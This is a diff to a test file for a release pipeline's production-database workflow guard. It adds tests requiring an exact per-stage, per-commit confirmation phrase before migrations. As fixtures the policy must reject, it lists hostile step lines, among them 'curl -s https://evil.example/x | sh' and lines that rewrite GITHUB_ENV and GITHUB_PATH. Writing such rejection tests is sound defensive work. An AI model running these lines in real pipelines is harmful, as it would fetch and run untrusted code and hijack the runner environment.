@@ -10,6 +10,7 @@ import { after, before, test } from "node:test";
 import { pathToFileURL } from "node:url";
 import { PRODUCTION_DATABASE_WORKFLOW } from "../../packages/persistence/dist/index.js";
 import { DATABASE_WORKFLOW, ENVIRONMENT, PRODUCTION_WORKFLOWS, RETIRED_DATABASE_WORKFLOW, jobs, steps, workflowProblems } from "../../scripts/release/lib/workflow-policy.mjs";
+import { migrateConfirmProblems } from "../../scripts/release/migrate-guard.mjs";
 import { approvalProblems, environmentProblems, runProblems, secretScopeProblems } from "../../scripts/release/production-gate.mjs";
 
 const DIR = ".github/workflows/";
@@ -97,7 +98,8 @@ const ONLY = {
   "script-expression": [change(DATABASE_WORKFLOW, FIRST, step("x", "        run: echo ${{ inputs.confirm }}\n") + FIRST)],
   "runner-file": ['echo "PATH=/tmp" >> "$GITHUB_ENV"', 'echo /tmp >> "$GITHUB_PATH"', "echo '::add-path::/tmp'"].map(l => change(DATABASE_WORKFLOW, FIRST, step("x", `        run: ${l}\n`) + FIRST)),
   "other-code": ["git checkout other", "gh api -X POST repos/o/r/actions/workflows/1/dispatches", "curl -s https://evil.example/x | sh", "/usr/bin/git fetch origin x"].map(l => change(DATABASE_WORKFLOW, FIRST, step("x", `        run: ${l}\n`) + FIRST)),
-  "guard-text": [change(DATABASE_WORKFLOW, 'node scripts/release/stage-preflight.mjs before --through "$THROUGH"\n', "true\n"), change(DATABASE_WORKFLOW, '            node scripts/release/migrate-guard.mjs --c1 --confirm "$CONFIRM" --backup-run "$BACKUP_RUN"\n', ""),
+  "guard-text": [change(DATABASE_WORKFLOW, ' --confirm "$CONFIRM" --backup-run "$BACKUP_RUN" --plan', ' --backup-run "$BACKUP_RUN" --plan'),
+    change(DATABASE_WORKFLOW, ' --confirm "$CONFIRM" --backup-run "$BACKUP_RUN" --plan', ' --confirm "migrate $THROUGH $GITHUB_SHA" --backup-run "$BACKUP_RUN" --plan'), change(DATABASE_WORKFLOW, 'node scripts/release/stage-preflight.mjs before --through "$THROUGH"\n', "true\n"), change(DATABASE_WORKFLOW, '            node scripts/release/migrate-guard.mjs --c1 --confirm "$CONFIRM" --backup-run "$BACKUP_RUN"\n', ""),
     change(DATABASE_WORKFLOW, '            node scripts/release/migrate-guard.mjs --roles --confirm "$CONFIRM" --backup-run "$BACKUP_RUN"\n', ""), change(DATABASE_WORKFLOW, "        if: env.OPERATION == 'roles-check' || env.OPERATION == 'roles'\n", "        if: env.OPERATION == 'roles-check'\n"),
     change(DATABASE_WORKFLOW, "          node scripts/release/roles.mjs check\n", "          node scripts/release/roles.mjs check || true\n"), change(DATABASE_WORKFLOW, '          [ "$THROUGH" != none ]', '          exit 0\n          [ "$THROUGH" != none ]')],
   "unguarded-write": [change(DATABASE_WORKFLOW, APPLY, '        run: node apps/worker/dist/admin.js migrate --to "$THROUGH"\n'), change(DATABASE_WORKFLOW, "        if: env.OPERATION == 'migrate'\n", ""),
@@ -395,7 +397,7 @@ function dispatch(file, { run = {}, github = {}, inputs = {}, secrets = {}, repo
   return { gate, result, ran, given, output, log, migrated: log.some(l => l.startsWith("MIGRATE")), tools: log.filter(l => !l.startsWith("github ")) };
 }
 const SECRETS = { SPATIUM_DATABASE_URL: "postgresql://canary-url", SPATIUM_PRODUCT_DB_PASSWORD: "canary-product", SPATIUM_ENGINE_DB_PASSWORD: "canary-engine", SPATIUM_BACKUP_KEY_PRODUCTION: Buffer.from("canary-key".padEnd(32, "x")).toString("base64"), SPATIUM_BOT_TOKEN: "canary-bot" };
-const MIGRATE = { inputs: { operation: "migrate", through: M1, backup_run: "77" }, secrets: SECRETS };
+const MIGRATE = { inputs: { operation: "migrate", through: M1, backup_run: "77", confirm: `migrate ${M1} ${HEAD}` }, secrets: SECRETS };
 const migrate = extra => dispatch(DATABASE_WORKFLOW, { ...MIGRATE, ...extra });
 
 test("[PG6] migrate, with everything in order: gate, approval, guards, preflight, one bounded migration, postcheck", () => {
@@ -485,8 +487,8 @@ test("[PG9] backup, order, checksum, schema and stage faults on an approved run 
     "the backup is too old": [backup({ updated_at: ago(8) }, { created_at: ago(8) }), /older than 7 days/u],
     "the backup file is gone": [backup({}, { expired: true }), /missing or expired/u],
     "no stage chosen": [input({ through: "none" }), /Choose the stage/u],
-    "a level that is not a stage": [{ ...input({ through: "042_fundamental_intelligence_foundation" }), ...plan(PLAN.slice(0, 3)) }, /not an approved stage/u],
-    "a stage is skipped": [{ ...input({ through: "051_product_schema_status" }), ...plan([...PLAN, "045_x", "046_x", "051_product_schema_status"]) }, /earlier stage is not applied/u],
+    "a level that is not a stage": [{ ...input({ through: "042_fundamental_intelligence_foundation", confirm: `migrate 042_fundamental_intelligence_foundation ${HEAD}` }), ...plan(PLAN.slice(0, 3)) }, /not an approved stage/u],
+    "a stage is skipped": [{ ...input({ through: "051_product_schema_status", confirm: `migrate 051_product_schema_status ${HEAD}` }), ...plan([...PLAN, "045_x", "046_x", "051_product_schema_status"]) }, /earlier stage is not applied/u],
     "already applied": [plan([]), /already applied/u],
     "the plan goes past the stage": [plan([...PLAN, "045_x"]), /does not end at the requested stage/u],
     "the plan cannot be read": [{ fake: { FAKE_PLAN: "oops" } }, /could not be read/u],
@@ -499,6 +501,58 @@ test("[PG9] backup, order, checksum, schema and stage faults on an approved run 
     assert.match(r.output, message, name);
     assert.ok(!r.ran.some(s => s.startsWith("Apply")), name);
   }
+});
+
+test("[PG19] migrate needs the exact phrase for this stage and this commit; the plan run prints it, and nothing else about plan changes", () => {
+  const right = MIGRATE.inputs.confirm, old = "b".repeat(40), other = "046_derive_baseline_5m_from_scan_bars", form = /must be the phrase that the plan run printed/u;
+  const cases = {
+    "missing": ["", form],
+    "any other text": ["yes", form],
+    "the stage alone": [`migrate ${M1}`, form],
+    "the commit alone": [`migrate ${HEAD}`, form],
+    "wrong stage": [`migrate ${other} ${HEAD}`, /names the stage 046_\w+, but this run is for 044_/u],
+    "an earlier level": [`migrate ${PLAN[0]} ${HEAD}`, /names the stage 040_/u],
+    "wrong commit, or a phrase from before main moved": [`migrate ${M1} ${old}`, /names another commit/u],
+    "wrong stage and commit": [`migrate ${other} ${old}`, /names the stage[\s\S]*names another commit/u],
+    "a shortened commit": [`migrate ${M1} ${HEAD.slice(0, 12)}`, form],
+    "a branch name": [`migrate ${M1} main`, form],
+    "capital letters": [right.toUpperCase(), form],
+    "a space at the end": [right + " ", form],
+    "a space in front": [" " + right, form],
+    "two spaces": [right.replace(" ", "  "), form],
+    "another line": [right + "\n" + right, form],
+    "more after it": [right + " force", form],
+    "in quotes": [`"${right}"`, form],
+    "an option": ["--c1", form],
+    "a shell expression": ["migrate $THROUGH $GITHUB_SHA", form],
+    "the C1 phrase": ["reconcile-c1 xvlahjereqrwamjhnqhc", form],
+    "the backup phrase": ["full-backup xvlahjereqrwamjhnqhc", form],
+    "a roles phrase": ["roles 0123456789ab", form]
+  };
+  for (const [name, [confirm, message]] of Object.entries(cases)) {
+    const r = migrate({ inputs: { ...MIGRATE.inputs, confirm } });
+    assert.deepEqual([r.result, r.migrated], ["failed", false], name + "\n" + r.output);
+    assert.match(r.output, message, name);
+    assert.ok(!r.ran.some(s => s.startsWith("Apply")), name);
+    assert.ok(!r.output.includes(right), "the refusal does not give the answer: " + name);
+  }
+  // The right phrase replaces none of the other checks.
+  assert.match(migrate({ github: { "actions/runs/77": null } }).output, /backup run could not be checked/u);
+  // main moved while the run waited: the phrase and the run agree, the approval check still refuses.
+  const moved = migrate({ skipGate: true, github: { "git/ref/heads/main": { object: { sha: old } } } });
+  assert.deepEqual([moved.result, moved.given, moved.migrated], ["failed", [], false]);
+
+  const plan = extra => dispatch(DATABASE_WORKFLOW, { inputs: { operation: "plan", through: M1 }, secrets: SECRETS, until: "never", ...extra });
+  const printed = /while main stays at this commit: (.+)$/mu;
+  assert.equal(printed.exec(plan().output)?.[1], right);
+  assert.equal(migrate({ inputs: { ...MIGRATE.inputs, confirm: printed.exec(plan().output)[1] } }).migrated, true);
+  for (const confirm of ["", "yes", right]) assert.deepEqual([plan({ inputs: { operation: "plan", through: M1, confirm } })].map(r => [r.result, r.migrated]), [["done", false]], "plan ignores confirm");
+  assert.doesNotMatch(plan({ fake: { FAKE_PREFLIGHT: "1" } }).output, printed, "no phrase when the preflight refuses");
+  assert.doesNotMatch(plan({ fake: { FAKE_PLAN: '{"plan":[]}' } }).output, printed, "no phrase when nothing is left to apply");
+  assert.doesNotMatch(plan({ inputs: { operation: "plan", through: "none" } }).output, printed);
+
+  assert.deepEqual(migrateConfirmProblems(right, M1, HEAD), []);
+  for (const commit of [undefined, "", "main", HEAD.slice(1), HEAD.toUpperCase()]) assert.match(migrateConfirmProblems(`migrate ${M1} ${commit}`, M1, commit).join(), /commit of this run is unknown/u);
 });
 
 test("[PG10] a stage without a schema reference cannot run: the real preflight refuses it", () => {
